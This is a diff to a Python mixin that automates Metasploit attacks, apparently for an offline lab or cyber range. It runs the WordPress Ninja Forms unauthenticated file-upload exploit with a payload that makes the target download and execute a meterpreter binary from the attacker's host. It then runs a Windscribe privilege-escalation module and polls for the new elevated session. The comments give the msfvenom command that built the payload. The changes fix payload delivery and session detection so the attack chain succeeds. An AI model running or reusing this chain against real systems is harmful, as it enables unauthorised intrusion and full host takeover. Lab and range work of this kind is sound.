@@ -62,17 +62,19 @@ class MsfModuleMixin:
         # because the lab has no internet, so the payload cannot come from a public
         # URL. The exe was generated with
         # `msfvenom -p windows/meterpreter/bind_tcp LPORT=4444 -f exe`.
+        # Run without a console: the console's options_str includes all default
+        # runoptions (~50 set commands), and MSF's console drops the payload line
+        # buried at the end, falling back to php/meterpreter/reverse_tcp.  The RPC
+        # execute() path passes the payload correctly.
         self.run_module(
                 module_type = 'exploit',
                 module_name = 'multi/http/wp_ninja_forms_unauthenticated_file_upload',
                 module_params = {'RHOSTS': rhost, 'TARGETURI': '/wordpress/', 'FORM_PATH': 'index.php/king-of-hearts/', 'RPORT': '80', 'AllowNoCleanup': True},
                 payload_name = 'php/download_exec',
                 payload_params = {'URL': f'http://{self.lhost}:8000/windows_bind_meterpreter_4444.exe'},
+                run_with_console = False,
         )
 
-        # Give the target time to download and run the exe (which binds 4444), then
-        # connect the matching bind handler as a background job. The shared console
-        # does not reliably apply a configured bind payload to multi/handler.
         time.sleep(15)
         return self._run_bind_handler(rhost, 'windows/meterpreter/bind_tcp', 4444)
 
@@ -223,7 +225,9 @@ class MsfModuleMixin:
         # is installed, not because of any misconfiguration. The module is x86-only,
         # so it takes an x86 meterpreter payload, and it predates the
         # AutoCheck/ForceExploit mixin, so SESSION is the only option it accepts.
-        result = self.run_module(
+        sessions_before = set(self.get_sessions().keys())
+
+        self.run_module(
                         module_type = 'exploit',
                         module_name = 'windows/local/windscribe_windscribeservice_priv_esc',
                         module_params = {'SESSION': session_id},
@@ -231,7 +235,15 @@ class MsfModuleMixin:
                         payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
                 )
 
-        return self.get_session_id(result, rhost)
+        for _ in range(18):
+            time.sleep(5)
+            new_sessions = set(self.get_sessions().keys()) - sessions_before
+            on_host = [s for s in new_sessions
+                       if self.get_sessions()[s].get('session_host') == rhost
+                       or self.get_sessions()[s].get('target_host') == rhost]
+            if on_host:
+                return str(sorted(on_host, key=int)[-1])
+        return None
 
     def post_shell_to_meterpreter(self, session_id: Any) -> str | None:
         self.run_module(
